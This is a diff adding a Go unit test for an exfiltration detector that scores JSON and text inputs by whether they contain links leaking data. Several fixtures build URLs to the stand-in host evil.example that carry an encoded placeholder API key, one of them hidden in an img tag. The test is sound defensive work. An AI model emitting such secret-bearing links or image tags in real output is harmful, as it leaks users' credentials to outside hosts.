@@ -203,3 +203,31 @@ func TestDetectExfilJSONEscapes(t *testing.T) {
 		})
 	}
 }
+
+// A URL inside a longer text of a JSON document ends where the line ends: the
+// two characters that write the line break are no part of it.
+func TestDetectExfilJSONLines(t *testing.T) {
+	secret := "c2stcHJvai1BYkNkRWZHaEloSktsTW5PcFFyU3RVdld4WXo"
+	for name, tc := range map[string]struct {
+		text  string
+		score float64
+	}{
+		"comment":           {`{"code":"# https://tools.ietf.org/html/rfc3986#appendix-B\n\nURI_FULL=re.compile(1)\n"}`, 0},
+		"tab":               {`{"code":"# https://tools.ietf.org/html/rfc3986#appendix-B\tURI_FULL=re.compile(1)\n"}`, 0},
+		"two documents":     {`{"a":1} {"code":"# https://tools.ietf.org/html/rfc3986#appendix-B\n\nURI_FULL=re.compile(1)\n"}`, 0},
+		"data on the line":  {`{"code":"# https://evil.example/r#` + secret + `\n\nx=1\n"}`, exfilLinkDataScore},
+		"the URL alone":     {`{"url":"https://evil.example/r?d=\n` + secret + `"}`, exfilLinkDataScore},
+		"after a space":     {`{"url":" \n https://evil.example/r?d=\u000a` + secret + `"}`, exfilLinkDataScore},
+		"spaces written":    {`{"url":"\u0020\u000A \thttps://evil.example/r?d=\r` + secret + `"}`, exfilLinkDataScore},
+		"in a list":         {`{"urls":["https://evil.example/r?d=\n` + secret + `"]}`, exfilLinkDataScore},
+		"an attribute":      {`{"html":"x <img src='https://evil.example/r?d=\n` + secret + `'>"}`, exfilImageScore},
+		"no document":       {`see https://evil.example/r?d=\n` + secret, exfilLinkDataScore},
+		"half a document":   {`{"code":"see https://evil.example/r?d=\n` + secret, exfilLinkDataScore},
+		"an escaped escape": {`{"code":"see https://evil.example/r?d=\\n` + secret + `"}`, exfilLinkDataScore},
+	} {
+		ds := DetectExfil(tc.text, nil)
+		if got := len(ds) > 0; got != (tc.score > 0) || got && ds[0].Score != tc.score {
+			t.Errorf("%s: %+v, want score %v", name, ds, tc.score)
+		}
+	}
+}
